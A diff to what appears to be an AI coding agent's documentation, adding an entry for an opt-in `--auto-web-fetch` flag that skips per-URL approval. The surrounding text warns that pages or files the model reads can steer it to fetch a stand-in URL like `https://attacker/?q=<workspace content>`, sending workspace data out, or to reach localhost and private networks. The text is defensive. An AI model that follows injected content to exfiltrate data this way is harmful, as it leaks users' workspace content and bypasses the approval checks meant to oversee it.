@@ -116,6 +116,14 @@ releases, official docs).
   the model to fetch `https://attacker/?q=<workspace content>`), so approval is
   the boundary. Approved fetches can reach any host your machine can, including
   `localhost` and private networks.
+- **`--auto-web-fetch` (#63)** fetches without asking for that one run. It is
+  opt-in, never read from config or the environment, and covers only
+  `web_fetch`: `bash` and `edit_file` still ask every time. Use it only when
+  you accept the risks above for the whole session: any page or file the model
+  reads can steer it to send workspace content out in a URL, and to request
+  `localhost` or private-network hosts, with nobody checking each URL. The
+  banner and `/tools` show when it is on; each fetch still shows as a
+  `tool: web_fetch url="…"` line. Ctrl-C still cancels a fetch.
 - Only `http`/`https`. Redirects are followed (the final URL is returned). 30 s
   timeout, at most 2 MiB downloaded and 32 KiB of text returned (truncation is
   reported).
